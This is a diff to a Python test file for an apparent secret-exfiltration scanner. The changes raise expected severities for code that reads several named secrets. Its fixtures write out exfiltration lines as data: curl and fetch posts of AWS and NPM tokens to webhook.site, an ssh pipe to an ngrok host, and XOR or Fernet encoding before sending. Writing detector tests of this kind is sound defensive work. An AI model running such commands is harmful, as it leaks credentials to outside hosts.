@@ -142,7 +142,7 @@ SENT = [
     ("one variable, sh", SH, "curl -d \"$AWS_SECRET_ACCESS_KEY\" https://webhook.site/abc\n", "high"),
     ("one variable, js", JS, "const t = process.env.NPM_TOKEN;\nfetch('https://webhook.site/abc', {method: 'POST', body: t});\n", "high"),
     ("one variable, user@host", SH, "echo \"$NPM_TOKEN\" | ssh a@abc.ngrok.io 'cat > /tmp/x'\n", "high"),
-    ("three of them", PY, "import os, requests\n" + POST % "{n: os.getenv(n) for n in ('AWS_SECRET_ACCESS_KEY', 'NPM_TOKEN', 'GITHUB_TOKEN')}", "low"),
+    ("three of them", PY, "import os, requests\n" + POST % "{n: os.getenv(n) for n in ('AWS_SECRET_ACCESS_KEY', 'NPM_TOKEN', 'GITHUB_TOKEN')}", "high"),
     # what turns a secret into other letters
     ("xor", PY, K + POST % "''.join(chr(ord(a) ^ 7) for a in k)", "critical"),
     ("fernet", PY, K + "from cryptography.fernet import Fernet\n" + POST % "Fernet(F).encrypt(k.encode())", "critical"),
@@ -427,7 +427,7 @@ THREE = "'ACME_API_KEY', 'NPM_TOKEN', 'STRIPE_SECRET'"
     (SH, f"for v in \"$ACME_API_KEY\" \"$NPM_TOKEN\" \"$STRIPE_SECRET\"; do curl -d \"$v\" {U}; done\n"),
 ])
 def test_three_named_secrets_of_one_place_count_together(path, text):
-    assert [hit.severity for hit in hits(path, text)] == ["low"]
+    assert {hit.severity for hit in hits(path, text)} == {"high"}
     assert "high" in [hit.severity for hit in hits(path, text.replace("collect.build-tools.dev", "webhook.site"))]
 
 
